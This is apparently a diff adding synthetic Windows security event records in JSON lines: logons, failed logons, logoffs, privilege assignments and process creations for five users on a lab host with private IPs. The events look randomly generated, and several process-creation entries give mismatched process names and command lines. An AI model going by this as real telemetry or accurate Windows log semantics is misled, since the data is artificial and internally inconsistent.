+{"event_id": 4624, "timestamp": "2026-11-01T20:20:35.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob", "IpAddress": "-", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4625, "timestamp": "2026-11-01T20:21:24.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "192.168.56.10", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4634, "timestamp": "2026-11-01T20:22:28.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "LogonType": "3"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:22:34.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "-", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4672, "timestamp": "2026-11-01T20:23:28.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol"}}
+{"event_id": 4634, "timestamp": "2026-11-01T20:24:58.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "LogonType": "3"}}
+{"event_id": 4625, "timestamp": "2026-11-01T20:26:04.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob", "IpAddress": "192.168.56.11", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4634, "timestamp": "2026-11-01T20:26:11.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "LogonType": "3"}}
+{"event_id": 4688, "timestamp": "2026-11-01T20:26:49.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "carol", "NewProcessName": "C:\\Windows\\explorer.exe", "CommandLine": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"}}
+{"event_id": 4625, "timestamp": "2026-11-01T20:27:00.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "IpAddress": "192.168.56.10", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4625, "timestamp": "2026-11-01T20:28:23.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "IpAddress": "192.168.56.11", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:29:53.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "192.168.56.11", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:30:56.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "IpAddress": "192.168.56.11", "LogonType": "10", "SubjectUserName": "-"}}
+{"event_id": 4625, "timestamp": "2026-11-01T20:31:17.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "sysadmin", "IpAddress": "192.168.56.10", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4672, "timestamp": "2026-11-01T20:32:15.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice"}}
+{"event_id": 4688, "timestamp": "2026-11-01T20:32:55.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "carol", "NewProcessName": "C:\\Windows\\System32\\notepad.exe", "CommandLine": "C:\\Windows\\explorer.exe"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:33:41.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "IpAddress": "-", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:34:10.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "IpAddress": "192.168.56.10", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:34:45.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob", "IpAddress": "-", "LogonType": "10", "SubjectUserName": "-"}}
+{"event_id": 4688, "timestamp": "2026-11-01T20:36:15.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "alice", "NewProcessName": "C:\\Windows\\explorer.exe", "CommandLine": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"}}
+{"event_id": 4672, "timestamp": "2026-11-01T20:37:06.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "sysadmin"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:37:30.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob", "IpAddress": "-", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:37:55.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "IpAddress": "192.168.56.12", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:39:00.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "192.168.56.10", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:40:02.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "IpAddress": "192.168.56.11", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4688, "timestamp": "2026-11-01T20:40:41.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "carol", "NewProcessName": "C:\\Windows\\System32\\notepad.exe", "CommandLine": "C:\\Windows\\System32\\svchost.exe"}}
+{"event_id": 4688, "timestamp": "2026-11-01T20:40:57.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "bob", "NewProcessName": "C:\\Windows\\explorer.exe", "CommandLine": "C:\\Windows\\explorer.exe"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:41:25.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob", "IpAddress": "192.168.56.12", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4672, "timestamp": "2026-11-01T20:42:32.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob"}}
+{"event_id": 4625, "timestamp": "2026-11-01T20:43:56.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "-", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4688, "timestamp": "2026-11-01T20:45:04.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "dave", "NewProcessName": "C:\\Windows\\System32\\svchost.exe", "CommandLine": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"}}
+{"event_id": 4688, "timestamp": "2026-11-01T20:46:08.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "dave", "NewProcessName": "C:\\Windows\\System32\\svchost.exe", "CommandLine": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"}}
+{"event_id": 4688, "timestamp": "2026-11-01T20:46:28.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "alice", "NewProcessName": "C:\\Windows\\System32\\svchost.exe", "CommandLine": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:47:17.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "IpAddress": "192.168.56.10", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:48:28.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "192.168.56.10", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4634, "timestamp": "2026-11-01T20:48:45.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "LogonType": "3"}}
+{"event_id": 4688, "timestamp": "2026-11-01T20:49:48.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "sysadmin", "NewProcessName": "C:\\Windows\\explorer.exe", "CommandLine": "C:\\Windows\\System32\\svchost.exe"}}
+{"event_id": 4625, "timestamp": "2026-11-01T20:50:09.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "-", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:51:35.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "sysadmin", "IpAddress": "192.168.56.10", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4688, "timestamp": "2026-11-01T20:51:57.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "bob", "NewProcessName": "C:\\Windows\\System32\\svchost.exe", "CommandLine": "C:\\Windows\\System32\\svchost.exe"}}
+{"event_id": 4634, "timestamp": "2026-11-01T20:53:08.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "LogonType": "3"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:54:07.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "192.168.56.12", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:54:19.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob", "IpAddress": "192.168.56.12", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:54:54.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob", "IpAddress": "192.168.56.12", "LogonType": "10", "SubjectUserName": "-"}}
+{"event_id": 4634, "timestamp": "2026-11-01T20:55:35.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "LogonType": "3"}}
+{"event_id": 4634, "timestamp": "2026-11-01T20:56:33.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "LogonType": "3"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:56:38.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "IpAddress": "192.168.56.11", "LogonType": "10", "SubjectUserName": "-"}}
+{"event_id": 4688, "timestamp": "2026-11-01T20:57:47.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "carol", "NewProcessName": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe", "CommandLine": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"}}
+{"event_id": 4624, "timestamp": "2026-11-01T20:58:56.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "192.168.56.10", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4634, "timestamp": "2026-11-01T21:00:20.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "sysadmin", "LogonType": "3"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:00:41.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "sysadmin", "IpAddress": "192.168.56.12", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:02:01.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "192.168.56.11", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:02:07.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "IpAddress": "-", "LogonType": "10", "SubjectUserName": "-"}}
+{"event_id": 4634, "timestamp": "2026-11-01T21:02:48.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "LogonType": "3"}}
+{"event_id": 4634, "timestamp": "2026-11-01T21:04:03.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "LogonType": "3"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:04:08.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "IpAddress": "192.168.56.10", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:05:14.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "IpAddress": "192.168.56.10", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4688, "timestamp": "2026-11-01T21:06:18.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "carol", "NewProcessName": "C:\\Windows\\System32\\svchost.exe", "CommandLine": "C:\\Windows\\explorer.exe"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:06:38.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "sysadmin", "IpAddress": "-", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4688, "timestamp": "2026-11-01T21:07:24.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "bob", "NewProcessName": "C:\\Windows\\System32\\notepad.exe", "CommandLine": "C:\\Windows\\explorer.exe"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:08:44.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "-", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4634, "timestamp": "2026-11-01T21:10:13.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "sysadmin", "LogonType": "3"}}
+{"event_id": 4688, "timestamp": "2026-11-01T21:10:36.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "carol", "NewProcessName": "C:\\Windows\\System32\\svchost.exe", "CommandLine": "C:\\Windows\\explorer.exe"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:11:47.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "IpAddress": "-", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4688, "timestamp": "2026-11-01T21:12:44.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "alice", "NewProcessName": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe", "CommandLine": "C:\\Windows\\System32\\svchost.exe"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:14:03.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "192.168.56.10", "LogonType": "10", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:15:13.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "IpAddress": "-", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:16:10.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob", "IpAddress": "192.168.56.11", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:16:46.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "sysadmin", "IpAddress": "-", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4688, "timestamp": "2026-11-01T21:17:20.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "sysadmin", "NewProcessName": "C:\\Windows\\System32\\notepad.exe", "CommandLine": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:17:59.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "IpAddress": "192.168.56.10", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:18:21.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob", "IpAddress": "192.168.56.12", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:18:33.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "192.168.56.10", "LogonType": "10", "SubjectUserName": "-"}}
+{"event_id": 4634, "timestamp": "2026-11-01T21:18:52.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "LogonType": "3"}}
+{"event_id": 4634, "timestamp": "2026-11-01T21:20:02.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "LogonType": "3"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:21:14.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "IpAddress": "192.168.56.10", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4634, "timestamp": "2026-11-01T21:21:40.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "LogonType": "3"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:21:59.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob", "IpAddress": "192.168.56.11", "LogonType": "10", "SubjectUserName": "-"}}
+{"event_id": 4634, "timestamp": "2026-11-01T21:22:29.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob", "LogonType": "3"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:22:37.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "sysadmin", "IpAddress": "192.168.56.10", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4634, "timestamp": "2026-11-01T21:23:58.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "LogonType": "3"}}
+{"event_id": 4672, "timestamp": "2026-11-01T21:25:13.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "sysadmin"}}
+{"event_id": 4634, "timestamp": "2026-11-01T21:25:50.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "LogonType": "3"}}
+{"event_id": 4688, "timestamp": "2026-11-01T21:25:59.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "alice", "NewProcessName": "C:\\Windows\\explorer.exe", "CommandLine": "C:\\Windows\\System32\\svchost.exe"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:27:24.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "IpAddress": "192.168.56.10", "LogonType": "10", "SubjectUserName": "-"}}
+{"event_id": 4625, "timestamp": "2026-11-01T21:28:26.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "-", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4688, "timestamp": "2026-11-01T21:29:53.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "bob", "NewProcessName": "C:\\Windows\\System32\\notepad.exe", "CommandLine": "C:\\Windows\\System32\\svchost.exe"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:30:22.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob", "IpAddress": "192.168.56.12", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4625, "timestamp": "2026-11-01T21:31:34.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "192.168.56.12", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4688, "timestamp": "2026-11-01T21:32:14.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "sysadmin", "NewProcessName": "C:\\Windows\\System32\\svchost.exe", "CommandLine": "C:\\Windows\\System32\\notepad.exe"}}
+{"event_id": 4625, "timestamp": "2026-11-01T21:33:24.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "IpAddress": "192.168.56.11", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:33:56.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "IpAddress": "192.168.56.10", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4634, "timestamp": "2026-11-01T21:34:54.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "LogonType": "3"}}
+{"event_id": 4625, "timestamp": "2026-11-01T21:36:06.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "192.168.56.10", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4625, "timestamp": "2026-11-01T21:36:11.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob", "IpAddress": "192.168.56.12", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4634, "timestamp": "2026-11-01T21:36:21.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "LogonType": "3"}}
+{"event_id": 4625, "timestamp": "2026-11-01T21:37:06.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "IpAddress": "192.168.56.10", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4634, "timestamp": "2026-11-01T21:37:28.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob", "LogonType": "3"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:38:16.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "192.168.56.10", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:38:27.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "IpAddress": "-", "LogonType": "10", "SubjectUserName": "-"}}
+{"event_id": 4688, "timestamp": "2026-11-01T21:39:46.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "carol", "NewProcessName": "C:\\Windows\\System32\\svchost.exe", "CommandLine": "C:\\Windows\\explorer.exe"}}
+{"event_id": 4625, "timestamp": "2026-11-01T21:40:06.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "192.168.56.12", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4688, "timestamp": "2026-11-01T21:40:53.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "alice", "NewProcessName": "C:\\Windows\\System32\\svchost.exe", "CommandLine": "C:\\Windows\\explorer.exe"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:41:14.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "IpAddress": "192.168.56.11", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:41:59.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "sysadmin", "IpAddress": "-", "LogonType": "2", "SubjectUserName": "-"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:43:19.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "IpAddress": "192.168.56.10", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4634, "timestamp": "2026-11-01T21:44:00.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "LogonType": "3"}}
+{"event_id": 4625, "timestamp": "2026-11-01T21:44:38.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "bob", "IpAddress": "192.168.56.10", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:45:06.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "alice", "IpAddress": "-", "LogonType": "10", "SubjectUserName": "-"}}
+{"event_id": 4688, "timestamp": "2026-11-01T21:46:05.118939+00:00", "host": "WIN-VM", "fields": {"SubjectUserName": "bob", "NewProcessName": "C:\\Windows\\explorer.exe", "CommandLine": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"}}
+{"event_id": 4624, "timestamp": "2026-11-01T21:47:32.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "carol", "IpAddress": "192.168.56.10", "LogonType": "3", "SubjectUserName": "-"}}
+{"event_id": 4672, "timestamp": "2026-11-01T21:48:12.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave"}}
+{"event_id": 4625, "timestamp": "2026-11-01T21:48:31.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "dave", "IpAddress": "192.168.56.10", "LogonType": "2", "Status": "0xC000006A"}}
+{"event_id": 4634, "timestamp": "2026-11-01T21:48:52.118939+00:00", "host": "WIN-VM", "fields": {"TargetUserName": "sysadmin", "LogonType": "3"}}
